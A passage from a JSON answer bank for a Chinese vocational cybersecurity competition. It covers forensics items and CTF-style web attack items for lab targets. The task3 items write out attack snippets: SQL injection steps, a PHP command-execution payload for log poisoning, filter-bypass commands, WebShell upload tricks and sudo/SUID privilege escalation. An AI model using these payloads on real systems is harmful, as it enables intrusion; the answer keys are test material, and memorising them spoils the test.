外联","scoring":"flag 提交","submitFormat":"flag{C2地址_端口}","qtype":"single","scene":"恶意进程已定位，它在非工作时段向外连接。关卡要求提交 C2 服务器地址与端口。","stem":"从内存镜像里挖 C2 地址的正确路径是？","options":["strings 镜像里随便找一个 IP 就是 C2","用 linux.sockstat / netscan 类插件列网络连接，筛恶意进程 PID 对应的 ESTABLISHED 外连，对端地址端口就是 C2，再与 traffic.pcap 交叉验证","看服务器自己的 IP 地址","ping 一下网关看延迟"],"answer":[1],"explanation":"C2 必须绑到恶意进程头上：先有 PID，再看这个 PID 的外连对端。strings 搜到的 IP 可能是日志、配置里的无关地址。内存连接与 pcap 流量两边对上，答案才稳。","keyPoints":"linux.sockstat 看连接与 PID 关联；筛 ESTABLISHED 且对端为外部地址；Wireshark 打开 traffic.pcap 按该 IP 过滤确认有持续通信。","trap":"易错点：把本地地址/本地端口当 C2 交上去；多个外连时没分清哪个属于恶意进程、哪个是正常业务。","source":"参考题库任务二关卡（职业院校技能大赛中职组，非官方原题答案）"},{"qkey":"tk2-cmd-history","task":"task2","level":"命令历史 · 攻击操作还原","scoring":"flag 提交","submitFormat":"flag{完整命令}（命令原文照抄，空格原样保留）","qtype":"single","scene":"从命令历史（如 /root/.bash_history）或内存中的命令行参数还原攻击者操作，提交其中用于下载恶意载荷的那条完整命令。","stem":"找这条下载命令并提交时，要注意什么？","options":["找 wget/curl 下载到 /tmp 等目录并随后执行的命令，提交时原文照抄、空格和参数一个不改","把命令改写成自己习惯的写法再提交","只提交命令名 wget 就够了","挑历史里最长的一条命令提交"],"answer":[0],"explanation":"下载载荷的命令特征：wget/curl 拉远程文件到临时目录，常跟 chmod +x、执行连在一起。flag 判分是字符串精确匹配，命令必须原文照抄，改一个空格、漏一个参数都判错。","keyPoints":"cat /root/.bash_history 或从磁盘镜像提取；内存里用 linux.bash 类插件还原历史；grep -E 'wget|curl' 先定位，再看上下文确认是下载载荷那条。","trap":"易错点：历史里有多条 wget/curl（正常运维也有），要结合下载目标和后续执行动作区分；提交时别把行号、提示符抄进去。","source":"参考题库任务二关卡（职业院校技能大赛中职组，非官方原题答案）"},{"qkey":"tk2-pcap-revshell","task":"task2","level":"流量分析 · 反弹 shell","scoring":"flag 提交","submitFormat":"flag{源IP_端口}","qtype":"single","scene":"traffic.pcap 是事发时段流量包。攻击者建立了反弹 shell（reverse shell）连接，关卡要求提交该连接所使用的源 IP 与端口。","stem":"在 Wireshark 里定位反弹 shell 连接，正确方法是？","options":["只看 HTTP 流量，反弹 shell 肯定走 HTTP","先看会话统计找长连接/异常端口会话，追踪 TCP 流确认流里是命令与回显的交互内容，再按题面字段取源 IP 与端口","找流量最大的会话就是反弹 shell","找 DNS 查询最多的域名"],"answer":[1],"explanation":"反弹 shell 是受害机主动外连攻击者监听端口，流量特征是长连接、双向小包交互、明文里能看到命令和回显。追踪 TCP 流看到 whoami、ls 之类交互才能定性，最后严格按题面要的源 IP/端口字段填，别把方向搞反。","keyPoints":"统计 → 会话看连接时长与包数；右键追踪 TCP 流看明文交互；过滤器 tcp.port==端口 缩小范围；确认哪端是攻击者、哪端是受害机再填字段。","trap":"易错点：源/目的方向填反——先想清楚题面问的是哪一端；把正常 SSH/业务长连接误判成反弹 shell，要靠流内容定性。","source":"参考题库任务二关卡（职业院校技能大赛中职组，非官方原题答案）"},{"qkey":"tk2-pcap-encrypted","task":"task2","level":"流量分析 · 加密通信","scoring":"flag 提交","submitFormat":"flag{加密算法_密文口令_明文口令}","qtype":"single","scene":"恶意程序与 C2 的通信经过加密。关卡要求提交加密算法名称、加密状态下的连接口令（密文）和解密后的明文口令。","stem":"破解这关的合理路径是？","options":["对着 pcap 猜口令","先分析样本 sample.elf（strings/readelf）找加密算法与密钥线索，再从 pcap 提取密文口令，按算法解密得到明文，三者一起提交","只提交算法名称，口令随便填","把密文当明文提交"],"answer":[1],"explanation":"加密通信关是样本分析+流量分析的合题：算法和密钥一般藏在样本里（strings 能看到算法名、密钥字符串），密文在流量里。先摸清算法再解密，顺序反了就是瞎猜。","keyPoints":"strings sample.elf | grep -iE 'aes|xor|rc4|des|key|pass'；Wireshark 追踪 C2 会话提取口令密文字段；按算法写小脚本或用 CyberChef 类工具解密验证明文可读。","trap":"易错点：密文/明文顺序填反；算法名大小写与样本里写法不一致；口令带了协议头尾的杂字符没剥干净。","source":"参考题库任务二关卡（职业院校技能大赛中职组，非官方原题答案）"},{"qkey":"tk2-file-stego","task":"task2","level":"文件隐写 · 数据提取","scoring":"flag 提交","submitFormat":"flag{...}（提交提取出的完整 flag 值）","qtype":"multi","scene":"用户主目录下的可疑图片 attach.jpg 里隐藏有信息。题面提示通过文件结构分析、编码转换或隐写检测提取隐藏的 flag。","stem":"排查这张图片的正确动作有哪些？（多选）","options":["file 看真实类型，binwalk 扫内部结构看有没有附加压缩包/文件","strings 搜可打印字符串，exiftool 看元数据里有没有藏东西","检查文件尾部附加数据（图片正常结束标记之后多出来的字节），Stegsolve 看通道/位平面","图片能正常打开就说明没藏东西，直接放弃"],"answer":[0,1,2],"explanation":"图片藏数据常见三路：尾部附加（binwalk/看文件尾）、元数据（exiftool）、像素隐写（Stegsolve 通道分析）。按从结构到像素的顺序逐层排除，提取出的数据可能还要再做编码转换（Base64 等）才见 flag。","keyPoints":"file attach.jpg；binwalk attach.jpg；strings attach.jpg | grep -i flag；exiftool attach.jpg；binwalk -e 分离附加文件；Stegsolve 逐通道看位平面。","trap":"易错点：提取出的字符串还要解一层编码才交，别把中间结果当 flag；flag 完整值照抄，大小写敏感。","source":"参考题库任务二关卡（职业院校技能大赛中职组，非官方原题答案）"},{"qkey":"tk2-sample-analysis","task":"task2","level":"样本分析 · 恶意特征","scoring":"flag 提交","submitFormat":"flag{MD5_行为特征1_行为特征2}（特征如 cron/systemd 持久化、反向连接、文件加密）","qtype":"multi","scene":"对从 /tmp 提取的 sample.elf 做静态与动态分析，提交 MD5 和两项恶意行为特征。","stem":"分析样本时哪些做法是对的？（多选）","options":["md5sum 算指纹，file/readelf 看 ELF 结构，strings 提取字符串找 C2 地址、命令、路径等线索","在隔离环境/沙箱里观察行为（写 cron/systemd、反向连接、加密文件），不在生产机上直接运行","直接在财务服务器上运行样本看它干什么","行为特征从证据里归纳：字符串和行为对得上哪两项就写哪两项"],"answer":[0,1,3],"explanation":"样本分析先静态后动态：静态看结构和字符串定性，动态必须在隔离环境。行为特征要言之有据——strings 里有 crontab 路径、C2 地址，就对应持久化、反向连接，别凭空编。","keyPoints":"md5sum sample.elf；file sample.elf；readelf -h sample.elf；strings sample.elf | grep -E 'cron|systemd|http|/tmp|socket'；特征写法参考题面示例用语。","trap":"易错点：在真实机器上跑样本二次感染；特征写得太泛（「很危险」）或与证据对不上；MD5 对改过的文件计算。","source":"参考题库任务二关卡（职业院校技能大赛中职组，非官方原题答案）"},{"qkey":"tk2-evidence-integrity","task":"task2","level":"电子证据 · 完整性要素","scoring":"flag 提交","submitFormat":"flag{校验算法_校验值_要素1_要素2_要素3}","qtype":"single","scene":"作为取证人员保证证据完整性与可追溯性：提交所分析镜像文件的完整性校验值（MD5 或 SHA256），并列出电子证据链中必须记录的 3 项要素。","stem":"证据链要素的正确理解是？","options":["只要有校验值就够了，其他不用记录","校验值之外还要记录证据来源/提取时间、提取工具与方法、保管与移交记录等，让证据从提取到分析全程可追溯","记录取证人员的个人爱好和天气","把镜像复制很多份就是证据链"],"answer":[1],"explanation":"完整性靠校验值证明「没被改」，可追溯靠证据链记录证明「从哪来、谁经手、怎么提取」。提取时间、工具方法、保管移交这类要素缺了，证据在法庭/裁判面前就站不住。","keyPoints":"sha256sum 镜像文件（或 md5sum，按提交的算法名对应）；要素围绕来源、时间、工具、保管人、移交记录选三项，写法简洁明确。","trap":"易错点：算法名与校验值对不上（写 SHA256 却交 MD5 值）；校验值抄错一位；要素写成无关信息。","source":"参考题库任务二关卡（职业院校技能大赛中职组，非官方原题答案）"},{"qkey":"tk2-mem-netconn","task":"task2","level":"内存取证 · 网络连接","scoring":"flag 提交","submitFormat":"flag{本地端口_对端IP_对端端口}","qtype":"single","scene":"从内存镜像提取当前网络连接，找出状态为 ESTABLISHED 且对端为外部地址的连接，提交本地端口、对端 IP、对端端口。","stem":"筛选这条连接时要注意什么？","options":["随便挑一条连接提交","状态必须是 ESTABLISHED（已建立），对端必须是外部地址（排除 127.0.0.1 和内网正常连接），再与恶意进程关联确认","LISTEN 状态的监听端口也算","对端是内网地址的更可疑"],"answer":[1],"explanation":"题面给了两个硬条件：ESTABLISHED + 对端外部。LISTEN 是监听没连上，TIME_WAIT 是已关闭，都不算。再与恶意进程 PID 对照，确认是恶意程序的外连而不是正常业务连接。","keyPoints":"linux.sockstat 列连接；筛 ESTABLISHED；排除回环与内网对端；提交顺序：本地端口_对端IP_对端端口。","trap":"易错点：本地端口与对端端口写反；把正常业务的外连（更新源、业务接口）当恶意连接。","source":"参考题库任务二关卡（职业院校技能大赛中职组，非官方原题答案）"},{"qkey":"tk2-persistence-autostart","task":"task2","level":"持久化排查 · 自启动","scoring":"flag 提交","submitFormat":"flag{文件路径_关键命令}","qtype":"single","scene":"恶意程序设置了开机自启动。要从磁盘镜像 disk.img 的 /etc/cron.d、/etc/systemd/system 与用户 crontab 中定位持久化项，提交文件路径与关键执行命令。","stem":"在磁盘镜像里找自启动项，正确方法是？","options":["把 disk.img 直接挂载成可写盘随便翻","只读方式处理镜像：fls 列目录、icat 提取文件内容，逐个看 cron.d、systemd 服务、用户 crontab 里指向恶意样本的条目","只看 /etc/cron.d 一个目录就够了","在内存镜像里找自启动配置"],"answer":[1],"explanation":"取证原则：原镜像只读，分析用提取副本。sleuthkit 的 fls 列文件、icat 按 inode 提取内容，不破坏镜像。三个位置都要看，持久化藏在哪一处事先不知道。","keyPoints":"fls -r disk.img 列文件树；icat disk.img \u003cinode> 提取文件；重点看 /etc/cron.d/*、/etc/systemd/system/*.service 的 ExecStart、/var/spool/cron/ 下用户 crontab。","trap":"易错点：可写挂载改动镜像破坏证据；关键命令抄漏参数；路径写成镜像内相对路径而非系统绝对路径。","source":"参考题库任务二关卡（职业院校技能大赛中职组，非官方原题答案）"},{"qkey":"tk2-login-audit","task":"task2","level":"登录审计 · 账号溯源","scoring":"flag 提交","submitFormat":"flag{源IP_首次登录时间}，如 flag{10.10.10.10_2026-11-19 23:41:07}","qtype":"single","scene":"分析 logs/auth.log，找出成功登录服务器的外部 IP，以及该 IP 首次登录成功的时间。","stem":"定位这个外部 IP 的正确打法是？","options":["统计 Failed password 最多的 IP","grep Accepted 成功登录记录，筛外部 IP，按时间排序取该 IP 最早一条成功登录","看 auth.log 最后一条记录的 IP","内网 IP 登录次数最多，就是它"],"answer":[1],"explanation":"账号溯源看成功登录：Accepted 记录里筛外部来源 IP，再取其首次成功时间。爆破失败的 IP 很多，真正进来的是成功那条；首次成功时间往往就是入侵起点，要和磁盘时间线、cron 首次执行互相印证。","keyPoints":"grep 'Accepted' logs/auth.log；awk 提取源 IP 统计；对目标 IP grep 后按时间排序取首条；注意 auth.log 时间格式与年份补全。","trap":"易错点：把爆破源 IP 当登录 IP（可能同一 IP，也可能换了）；首次成功取成了首次尝试；时间格式与示例不一致。","source":"参考题库任务二关卡（职业院校技能大赛中职组，非官方原题答案）"},{"qkey":"tk2-disk-timeline","task":"task2","level":"磁盘取证 · 文件时间线","scoring":"flag 提交","submitFormat":"flag{时间点_绝对路径}，时间格式如 2026-11-19 23:43:10","qtype":"single","scene":"用 fls/mactime 对 disk.img 生成时间线，定位恶意样本被写入磁盘的时间（mtime），提交该时间点及被写入文件的绝对路径。","stem":"生成并使用文件时间线的正确流程是？","options":["fls -r -m / disk.img 生成 bodyfile，再用 mactime 按时间排序输出，找样本路径对应的 mtime","直接 ls -la 看文件时间就行，不用镜像工具","看样本的 atime（访问时间）就是写入时间","mactime 输出里随便挑一个时间提交"],"answer":[0],"explanation":"sleuthkit 时间线标准流程：fls -r -m 生成带 MACB 时间的 bodyfile，mactime 排序成时间线。题面要 mtime（内容修改/写入时间），别拿 atime/ctime 充数，路径要绝对路径。","keyPoints":"fls -r -m / disk.img > body.txt；mactime -b body.txt -d 按天/时间输出；grep 样本文件名定位其 mtime 行；与登录审计、cron 首次执行时间串成入侵链。","trap":"易错点：MACB 四种时间分不清（m=修改、a=访问、c=元数据变更、b=创建）；时区偏差导致时间差几小时，提交前确认镜像时区口径。","source":"参考题库任务二关卡（职业院校技能大赛中职组，非官方原题答案）"},{"qkey":"tk2-log-attack-window","task":"task2","level":"日志分析 · 攻击时段","scoring":"flag 提交","submitFormat":"flag{整点时间_命令关键字}，时间格式如 2026-11-20 02:00:00","qtype":"single","scene":"结合 logs/syslog 与 logs/cron，判断恶意任务首次执行的整点时间，并提交该时段内 cron 执行的可疑命令关键字。","stem":"判断「首次执行的整点时间」靠什么？","options":["看 syslog 文件的修改时间","cron 日志里找可疑命令的执行记录，按时间排序取最早一条，其所在整点就是答案，再提取命令关键字","挑凌晨的时间猜一个整点","看服务器开机时间"],"answer":[1],"explanation":"cron 每次执行都在日志留痕：logs/cron 记录执行时间和命令。把可疑命令的执行记录按时间排序，最早一条落在哪个整点时段，答案就是那个整点；关键字取命令里最能标识恶意行为的词（如样本名、下载地址）。","keyPoints":"grep -iE 'cron|CRON' logs/cron logs/syslog；按时间排序找可疑命令首现；与磁盘时间线样本写入时间、登录时间对照，顺序应为登录→写入→首次执行。","trap":"易错点：把后续周期性执行当首次；整点时间格式写成 2:00 而非 02:00:00；关键字抄成整条命令或无关词。","source":"参考题库任务二关卡（职业院校技能大赛中职组，非官方原题答案）"},{"qkey":"tk3-sensitive-file","task":"task3","level":"信息收集 · 敏感文件泄露","scoring":"flag 提交 · 3 分","submitFormat":"flag{...}（区分大小写，无多余空格）","qtype":"multi","scene":"目标站点在开发上线时遗留了不应对外公开的目录与文件。题面提示通过目录探测、robots.txt 与页面源码分析找隐藏的 flag。","stem":"信息收集的正确动作有哪些？（多选）","options":["先看 /robots.txt，Disallow 里常藏着不想被收录的敏感路径","看页面源码注释、隐藏链接，目录探测扫 backup、admin、.bak、www.zip 等常见遗留文件","一上来就对登录框爆破密码","发现备份文件（如 index.php.bak、网站压缩包）下载下来翻源码找 flag 或凭据"],"answer":[0,1,3],"explanation":"敏感文件泄露关拼的是信息收集细致程度：robots.txt 指路、源码注释留痕、目录探测扫遗留备份。爆破是下下策，这关的 flag 就藏在「不该公开却公开了」的文件里。","keyPoints":"curl 目标/robots.txt；查看页面源代码搜注释；dirsearch/gobuster 扫目录；常见遗留：.bak、.swp、www.zip、backup.sql、phpinfo.php。","trap":"易错点：只扫目录不看 robots 和源码注释；下载的备份包没翻完（flag 可能在源码注释或配置文件里）。","source":"参考题库任务三关卡（职业院校技能大赛中职组，非官方原题答案）"},{"qkey":"tk3-vcs-leak","task":"task3","level":"源码泄露 · 版本控制文件","scoring":"flag 提交 · 3 分","submitFormat":"flag{...}","qtype":"single","scene":"站点部署时把版本库目录一并上传到了 Web 根目录。题面要求利用源码泄露获取数据库连接信息，读取数据库中的 flag。","stem":"利用 .git 泄露的正确链路是？","options":["访问 /.git/ 确认存在 → 用 git-dumper 类工具还原完整源码 → 在配置文件里找数据库账号密码 → 连数据库读 flag 表","直接访问 /.git/ 就能看到 flag 明文","把 .git 目录删掉就能拿到 flag","对 .git 目录做 SQL 注入"],"answer":[0],"explanation":".git 泄露的价值是还原源码：objects 里存着全部历史文件，用工具重建仓库后翻 config 类文件拿数据库凭据，再连库读 flag。注意历史提交里可能还有被删掉的旧配置，git log 一起看。","keyPoints":"curl 目标/.git/HEAD 确认；git-dumper 或 GitHack 还原；grep -rnE 'password|db_|mysql' 源码找凭据；mysql -h 目标 -u 账号 -p 连库查 flag 表。","trap":"易错点：只还原当前版本漏了历史提交里的凭据；数据库不对外开放时要想办法通过 Web 应用本身读数据。","source":"参考题库任务三关卡（职业院校技能大赛中职组，非官方原题答案）"},{"qkey":"tk3-sqli-union","task":"task3","level":"SQL 注入 · 联合查询","scoring":"flag 提交 · 3 分","submitFormat":"flag{...}","qtype":"single","scene":"商品查询功能存在字符型注入。题面要求利用联合查询获取数据库中 flag 表的内容。","stem":"字符型联合查询注入的标准步骤是？","options":["直接 union select 猜列数，猜对为止","先用单引号确认注入并闭合 → order by 定列数 → union select 找回显位 → 查 information_schema 拿表名列名 → 读 flag 表","先删库再恢复","用 sleep 延时逐字猜 flag"],"answer":[1],"explanation":"字符型注入先闭合引号、注释掉后面语句；order by 二分定列数；union select 把回显位换成要查的数据；information_schema 是地图，先查表结构再精准读 flag 表。延时盲注是没回显时才用的慢办法。","keyPoints":"id=1' 报错确认；id=1' order by N-- 定列数；id=-1' union select 1,2,3-- 找回显；union select 查 information_schema.tables/columns；最后读 flag 表字段。","trap":"易错点：字符型忘闭合引号、注释符后不加空格；原查询有结果时 union 数据不回显，要让前半查询查不到数据（如 id=-1）。","source":"参考题库任务三关卡（职业院校技能大赛中职组，非官方原题答案）"},{"qkey":"tk3-sqli-blind","task":"task3","level":"SQL 注入 · 布尔盲注","scoring":"flag 提交 · 3 分","submitFormat":"flag{...}","qtype":"single","scene":"登录接口存在注入，但页面不回显查询结果。题面要求利用布尔盲注或时间盲注逐字符提取 flag。","stem":"布尔盲注提取 flag 的正确方法？","options":["构造真假条件看页面响应差异（长度/内容/状态），用 substr 逐位判断字符，写脚本自动化二分提取","union select 直接把 flag 显示出来","刷新页面等 flag 自己出现","把参数改成 admin 就能登录看 flag"],"answer":[0],"explanation":"无回显注入靠「页面反应」当信号：条件为真一个样、为假另一个样。用 substr((select flag from flag),i,1) 逐位与字符集比较，二分查找加速，脚本跑完拼出 flag。布尔信号不明显时退到时间盲注用 sleep 延时当信号。","keyPoints":"先测 length() 定 flag 长度；substr+ascii 二分逐字；真假响应先各存一份样本对比；脚本控制请求频率，别把靶机打挂。","trap":"易错点：没先确认真假响应差异就开跑，提取全是错位字符；字符集漏了下划线、大括号等 flag 常见符号。","source":"参考题库任务三关卡（职业院校技能大赛中职组，非官方原题答案）"},{"qkey":"tk3-upload-bypass","task":"task3","level":"文件上传 · 绕过","scoring":"flag 提交 · 3 分","submitFormat":"flag{...}（上传 WebShell 获取权限后读取根目录 flag）","qtype":"multi","scene":"头像上传功能仅校验前端扩展名，服务端使用黑名单过滤。题面要求绕过校验上传 WebShell，获取服务器权限后读取根目录下的 flag。","stem":"绕过这类校验的可用手法有哪些？（多选）","options":["抓包改请求：前端校验在浏览器里，绕过页面直接发包上传 .php","黑名单绕过：试 .phtml、.php5、大小写 .PHP、双写等黑名单没覆盖的扩展名（取决于服务器解析配置）","改 Content-Type 和文件头伪装成图片，配合解析漏洞让服务器当 PHP 执行","把文件改名成 flag.php 就能直接读到 flag"],"answer":[0,1,2],"explanation":"前端校验形同虚设，抓包直发即可；服务端黑名单总有漏网扩展名，关键看服务器把哪些扩展名当 PHP 解析。上传成功后访问 WebShell 执行命令读根目录 flag，链路才算走完。","keyPoints":"Burp 抓上传包改扩展名重放；依次试 phtml/php5/PHP/双写；上传后访问返回路径验证执行；WebShell 里 cat /flag 或根目录 flag 文件。","trap":"易错点：上传成功但文件被重命名/存到不可访问目录，要从响应里确认落盘路径；只上传不验证执行，空欢喜。","source":"参考题库任务三关卡（职业院校技能大赛中职组，非官方原题答案）"},{"qkey":"tk3-lfi-log-poison","task":"task3","level":"文件包含 · 日志投毒","scoring":"flag 提交 · 3 分","submitFormat":"flag{...}","qtype":"single","scene":"页面存在本地文件包含（LFI）。题面要求结合访问日志写入与文件包含读取，执行系统命令获取 flag。","stem":"日志投毒打 LFI 的正确链路是？","options":["先用 ../ 穿越确认包含点并读 /etc/passwd 验证 → 把 PHP 代码写进 User-Agent 访问站点，使其记入 access.log → 再用包含参数包含日志文件触发代码执行","直接包含 /etc/shadow 读密码","把日志文件删掉就能执行命令","包含远程 URL 就行，不用管 allow_url_include"],"answer":[0],"explanation":"LFI 本身只能读文件，日志投毒是把「读」变「执行」：攻击者可控的 User-Agent/Referer 会被写进 access.log，往里塞 PHP 代码，再包含日志文件，代码就被当 PHP 执行。先确认包含点和日志路径再投毒。","keyPoints":"?file=../../../../etc/passwd 验证穿越；php://filter/convert.base64-encode/resource= 读源码；User-Agent 塞 \u003c?php system($_GET['cmd']);?>；包含日志路径后带 cmd 参数执行。","trap":"易错点：日志路径猜错（Nginx/Apache 路径不同）；投毒代码被日志转义或截断；包含日志时页面输出巨大要耐心找执行结果。","source":"参考题库任务三关卡（职业院校技能大赛中职组，非官方原题答案）"},{"qkey":"tk3-rce-filter-bypass","task":"task3","level":"命令执行 · 过滤绕过","scoring":"flag 提交 · 3 分","submitFormat":"flag{...}（构造绕过语句读取根目录 flag）","qtype":"multi","scene":"网络诊断功能存在命令拼接执行，且过滤了部分关键字（如空格、cat、flag 等）。题面要求构造绕过语句读取根目录下 flag。","stem":"常见过滤绕过手法有哪些？（多选）","options":["空格被过滤：用 $IFS、${IFS}、重定向 \u003c 代替空格","关键字被过滤：引号拼接 c'a't、反斜杠 ca\\t、变量拼接、通配符 /fl* 代替完整文件名","命令分隔符：; | || && `命令` $(命令) 换着试，总有一种没被过滤","cat 被过滤就放弃，换 tac、more、head、nl 等替代命令读文件"],"answer":[0,1,2,3],"explanation":"命令执行过滤绕过是组合拳：分隔符决定怎么拼命令，空格替代决定怎么传参，关键字拆分/通配符/替代命令决定怎么绕黑名单。先小步测试哪些字符被过滤，再组装完整 payload 读 /flag。","keyPoints":"逐个测 ; | && 空格 cat flag 哪些被拦；cat$IFS/fl* 经典组合；echo 读文件、base64 编码输出绕回显过滤；先 whoami/id 验证执行再读 flag。","trap":"易错点：一上来就组装超长 payload，出错不知道哪段被拦；忘了 flag 可能在根目录不同文件名，先 ls / 看清。","source":"参考题库任务三关卡（职业院校技能大赛中职组，非官方原题答案）"},{"qkey":"tk3-php-unserialize","task":"task3","level":"PHP 反序列化 · 魔术方法","scoring":"flag 提交 · 3 分","submitFormat":"flag{...}","qtype":"single","scene":"页面提供一段 PHP 源码，可控参数经过 unserialize。题面要求审计魔术方法调用链，构造 payload 读取 flag 文件。","stem":"构造反序列化 payload 的正确思路是？","options":["随便传一段序列化字符串碰运气","审计源码找魔术方法（__wakeup/__destruct/__toString/__get 等）组成利用链，控制对象属性值（如文件路径），在本地写 PHP 脚本生成序列化字符串再提交","把参数改成 admin 就能读 flag","对 unserialize 参数做 SQL 注入"],"answer":[1],"explanation":"反序列化关拼代码审计：先看哪些类的魔术方法会被自动触发、链条最终落到读文件/执行命令的危险操作，再反推需要控制哪些属性。payload 用本地 PHP 按相同类结构生成，手工拼字符串容易错。","keyPoints":"grep 魔术方法：__wakeup __destruct __toString __get __set __invoke；追属性流向找 file_get_contents/include 等终点；本地构造对象 serialize 后 URL 编码提交。","trap":"易错点：private/protected 属性序列化带 \\0 类名\\0 前缀，手工改字符串会破坏长度；属性长度字段 s:N 必须与实际字符串长度一致。","source":"参考题库任务三关卡（职业院校技能大赛中职组，非官方原题答案）"},{"qkey":"tk3-php-weak-type","task":"task3","level":"PHP 弱类型 · 比较绕过","scoring":"flag 提交 · 3 分","submitFormat":"flag{...}（绕过登录进入后台获取 flag）","qtype":"multi","scene":"登录逻辑使用 == 弱类型比较密码哈希。题面要求利用弱类型比较绕过登录，进入后台获取 flag。","stem":"PHP 弱类型比较的可用绕过有哪些？（多选）","options":["0e 开头的哈希（magic hash）：md5 值形如 0e12345 时 == 比较会被当科学计数法 0，与另一个 0e 哈希相等","传数组参数：md5(数组) 返回 null/报错，null == null 或与空比较成立时绕过（取决于代码写法）","整数 0 与字符串用 == 比较：0 == '任意字符串' 在旧版 PHP 中为真","把密码改成 123456 弱口令爆破"],"answer":[0,1,2],"explanation":"弱类型关的核心是 == 会做类型转换：0e 哈希被当 0、数组让 md5 返回 null、0 与字符串比较为真。先审计登录代码到底怎么比（md5 后比、直接比、strcmp 比），再选对应绕过，strcmp 传数组返回 null 也是经典款。","keyPoints":"看源码确认比较方式；0e 哈希找已知 magic hash 密码；参数改成 a[]=1 传数组；strcmp 绕过传数组使返回 null==0 成立。","trap":"易错点：PHP 8 起 0 == '字符串' 已为假，要结合靶机 PHP 版本选手法；=== 强比较不存在弱类型绕过，别硬打。","source":"参考题库任务三关卡（职业院校技能大赛中职组，非官方原题答案）"},{"qkey":"tk3-multi-encoding","task":"task3","level":"加解密 · 多层编码","scoring":"flag 提交 · 3 分","submitFormat":"flag{...}","qtype":"single","scene":"页面给出一段密文，经过三层处理：字母位移替换（凯撒）、单字节异或、一种常见文本编码，处理顺序需自行判断；异或密钥为一个可打印 ASCII 字符，可枚举确定。","stem":"逐层逆向还原的正确策略是？","options":["三层一起猜，猜中为止","先认文本编码层（如 Base64 特征字符集与 = 填充）解开一层，再枚举单字节异或 256 种密钥看哪种出现可读文本/flag 特征，最后凯撒位移逐个试 25 种","只解 Base64 就交答案","把密文当 flag 直接提交"],"answer":[1],"explanation":"多层编码靠特征识别顺序：Base64/Hex 这类文本编码外形最明显先解；单字节异或枚举 256 个密钥，用 flag{ 或可读英文当判据；凯撒只有 25 种位移逐个试。每解一层都检查结果是否更像明文，顺序错了就换序重试。","keyPoints":"看字符集判断编码：Base64 含 +/=、Hex 全是 0-9a-f；异或枚举脚本逐个密钥试并筛可打印率；凯撒用工具批量位移看 flag{ 出现在哪一档。","trap":"易错点：处理顺序判断反了还硬解；异或密钥限定可打印 ASCII，枚举范围别漏；解出 flag 后大小写照抄。","source":"参考题库任务三关卡（职业院校技能大赛中职组，非官方原题答案）"},{"qkey":"tk3-lsb-stego","task":"task3","level":"隐写 · 图片 LSB","scoring":"flag 提交 · 3 分","submitFormat":"flag{...}","qtype":"single","scene":"下载图片附件，图片正常显示但体积异常。题面提示通过 LSB 检测、通道分析或附加数据提取找出 flag。","stem":"排查顺序应该是？","options":["先 binwalk/strings 排除尾部附加和元数据藏数据，再用 zsteg/Stegsolve 做 LSB 通道分析提取最低有效位数据","直接把图片改扩展名成 zip 解压","图片体积大说明分辨率高，不用查","只看图片画面内容，flag 就写在图上"],"answer":[0],"explanation":"体积异常先查结构：binwalk 看附加文件、strings 看明文，都没有再上 LSB——数据藏在像素最低位，肉眼看不出，zsteg 能自动扫通道组合，Stegsolve 逐位平面看。提取出的数据可能还要再解编码。","keyPoints":"binwalk 图片；strings 图片 | grep flag；zsteg 图片（PNG）；Stegsolve 打开看各通道位平面；提取字节流后查文件头/编码再还原。","trap":"易错点：LSB 提取的通道顺序（RGB/BGR）和位序不对会得到乱码，要多试组合；JPEG 一般不做 LSB，先确认图片格式。","source":"参考题库任务三关卡（职业院校技能大赛中职组，非官方原题答案）"},{"qkey":"tk3-pcap-restore","task":"task3","level":"流量分析 · 协议还原","scoring":"flag 提交 · 3 分","submitFormat":"flag{...}","qtype":"single","scene":"下载流量包，包内包含一次完整的文件传输与一次 HTTP 登录。题面要求还原传输的文件内容，提交其中隐藏的 flag。","stem":"还原文件传输的正确方法？","options":["逐个包手工抄数据","Wireshark 先看协议分级定位传输协议（HTTP/FTP 等），导出对象或追踪流提取文件内容，再在还原文件里找 flag；HTTP 登录流可交叉确认凭据","只看 DNS 流量","把 pcap 改名成 zip 解压"],"answer":[1],"explanation":"流量还原先定协议：文件传输走 HTTP 就导出 HTTP 对象，走 FTP 就追踪数据流拼文件。还原出的文件可能还要解压/解码才见 flag，HTTP 登录的账号密码有时就是解压密码，两个线索要串起来。","keyPoints":"统计 → 协议分级；文件 → 导出对象 → HTTP；追踪 TCP 流看登录凭据；tshark -r 包 --export-objects http,目录 批量导出。","trap":"易错点：导出的文件不完整（分段没拼全）；flag 藏在还原文件的注释/元数据里，只看正文会漏。","source":"参考题库任务三关卡（职业院校技能大赛中职组，非官方原题答案）"},{"qkey":"tk3-privesc-sudo","task":"task3","level":"Linux 提权 · sudo 配置","scoring":"flag 提交 · 3 分","submitFormat":"flag{...}（提权后读取 /root/flag）","qtype":"single","scene":"页面已提供一个以 www-data 权限运行的 WebShell。服务器存在不安全的 sudo 配置，命令历史中遗留了可利用的线索。题面要求本地信息收集与提权，读取 /root/flag。","stem":"sudo 提权的第一步和利用思路是？","options":["直接 sudo su 猜 root 密码","先 sudo -l 看当前用户能免密以 root 执行哪些命令，再查命令历史找线索，对照 GTFOBins 用该命令逃逸出 root shell 读 /root/flag","把 /etc/sudoers 删掉","重启服务器进单用户模式"],"answer":[1],"explanation":"sudo 提权先摸底：sudo -l 列出 NOPASSWD 可执行命令，vim、find、less、awk 等常见命令都能通过 GTFOBins 手法逃逸到 root shell。命令历史里的线索常直接指向可利用的命令或路径。","keyPoints":"id 确认当前权限；sudo -l 看授权；history/cat ~/.bash_history 找线索；GTFOBins 查对应命令的 sudo 逃逸写法；提权后 cat /root/flag。","trap":"易错点：sudo 需要密码时先看历史/配置文件里有没有遗留密码；WebShell 环境无交互终端，逃逸手法要选能直接执行命令输出的变体。","source":"参考题库任务三关卡（职业院校技能大赛中职组，非官方原题答案）"},{"qkey":"tk3-privesc-suid","task":"task3","level":"Linux 提权 · SUID 程序","scoring":"flag 提交 · 3 分","submitFormat":"flag{...}（提权后读取 /root/flag）","qtype":"single","scene":"已获得低权限 Shell。服务器上存在配置不当的 SUID 程序，题面要求利用其完成提权，读取 /root/flag。","stem":"找并利用 SUID 程序的正确方法是？","options":["find / -perm -4000 2>/dev/null 列全部 SUID 程序，排除系统自带正常项，找非常规的那个，对照 GTFOBins 利用","把所有 SUID 程序都运行一遍看哪个报错","chmod 给自己的脚本加 SUID 就能提权","只看 /usr/bin 目录就够了"],"answer":[0],"explanation":"SUID 程序以文件属主（常是 root）权限运行，配置不当的非常规 SUID 就是提权入口。先全盘列 SUID 与系统正常清单对比，异常的那个查 GTFOBins 